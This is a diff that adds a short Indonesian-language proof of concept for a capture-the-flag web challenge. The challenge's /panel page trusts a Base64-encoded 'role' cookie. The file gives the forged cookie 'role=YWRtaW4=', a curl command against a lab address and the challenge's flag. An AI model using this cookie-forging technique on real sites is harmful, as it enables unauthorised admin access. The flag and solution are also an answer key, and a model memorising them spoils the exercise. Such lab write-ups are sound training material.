@@ -1,0 +1,13 @@
+=== POC WEB-04 : Weak Cookie (/panel) ===
+
+Halaman /panel mengecek hak akses dari Cookie "role" yang cuma di-encode pakai
+Base64 (default: "guest" -> "Z3Vlc3Q="). Encode kata "admin" ke Base64 menjadi
+"YWRtaW4=", lalu ganti nilai cookie role lewat DevTools (F12) atau kirim lewat
+curl dengan flag -b (cookie).
+
+>>> PAYLOAD / COMMAND <<<
+Cookie: role=YWRtaW4=
+curl -s -b "role=YWRtaW4=" "http://192.168.56.1:8081/panel" | grep "LKS{"
+
+>>> FLAG <<<
+LKS{cookie_base64_mudah_ditebak}
